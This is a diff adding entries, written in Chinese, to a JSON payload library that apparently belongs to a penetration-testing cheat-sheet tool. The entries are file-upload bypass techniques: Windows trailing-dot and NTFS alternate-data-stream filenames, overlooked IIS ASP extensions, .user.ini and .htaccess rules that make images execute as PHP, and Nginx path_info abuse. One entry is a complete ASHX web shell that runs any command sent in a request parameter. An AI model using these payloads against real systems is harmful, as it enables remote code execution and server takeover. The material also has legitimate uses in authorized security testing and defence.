@@ -190,6 +190,125 @@
       "vars": [],
       "risk": "low",
       "source": "OWASP File Upload Cheat Sheet"
+    },
+    {
+      "id": "upload-win-trailing-dot",
+      "title": "Windows 末尾点绕过",
+      "category": "内容绕过",
+      "code": "shell.php.",
+      "desc": "Windows 会忽略文件名末尾的点，落盘后可能仍以 .php 解析，绕过后缀校验。",
+      "tags": [
+        "upload",
+        "windows",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-win-ads",
+      "title": "NTFS 备用数据流",
+      "category": "内容绕过",
+      "code": "shell.php::$DATA",
+      "desc": "NTFS 备用数据流语法，部分校验按字符串截取后缀而实际落盘为 shell.php。",
+      "tags": [
+        "upload",
+        "windows",
+        "ads"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-asp-cer",
+      "title": "ASP 冷门扩展名",
+      "category": "ASP 场景",
+      "code": "shell.cer / shell.asa / shell.cdx",
+      "desc": "IIS 默认可解析的 ASP 扩展不止 .asp，黑名单常漏掉这些后缀。",
+      "tags": [
+        "upload",
+        "asp",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-ashx",
+      "title": "ASPX 轻量处理程序",
+      "category": "ASP 场景",
+      "code": "<%@ WebHandler Language=\"C#\" Class=\"H\" %><script runat=\"server\">public class H:IHttpHandler{public void ProcessRequest(HttpContext c){c.Response.Write(System.Diagnostics.Process.Start(\"cmd.exe\",\"/c \"+c.Request[\"cmd\"]));}public bool IsReusable{get{return false;}}}</script>",
+      "desc": "ashx 为轻量处理程序，常被排除在后缀黑名单之外，需确认服务器是否启用。",
+      "tags": [
+        "upload",
+        "aspx",
+        "ashx"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-userini-append",
+      "title": ".user.ini 追加包含",
+      "category": "解析与配置",
+      "code": "auto_append_file=shell.jpg",
+      "desc": ".user.ini 每个目录生效，auto_append_file 会在每个 PHP 请求末尾包含指定文件。",
+      "tags": [
+        "upload",
+        "php",
+        "ini"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-htaccess-sethandler",
+      "title": ".htaccess 处理器劫持",
+      "category": "解析与配置",
+      "code": "<FilesMatch \"\\.jpg$\">\nSetHandler application/x-httpd-php\n</FilesMatch>",
+      "desc": "用 FilesMatch 把 .jpg 交给 PHP 处理器，比 AddType 更隐蔽，需确认 AllowOverride 开启。",
+      "tags": [
+        "upload",
+        "apache",
+        "htaccess"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-nginx-pathinfo",
+      "title": "Nginx path_info 解析",
+      "category": "解析与配置",
+      "code": "/upload/shell.jpg/.php",
+      "desc": "Nginx 配置 path_info 时，图片后缀后接 /.php 可能被当作 PHP 执行。",
+      "tags": [
+        "upload",
+        "nginx",
+        "pathinfo"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "upload-detect-reencode",
+      "title": "二次渲染检测",
+      "category": "解析与配置",
+      "code": "上传含 PHP 代码的图片后访问，若代码失效说明服务端做了二次渲染（重新编码图片）",
+      "desc": "二次渲染会破坏图片中的恶意代码，此时应改用图片马或 metadata 注入思路，不要反复试后缀。",
+      "tags": [
+        "upload",
+        "detect"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
     }
   ]
 }
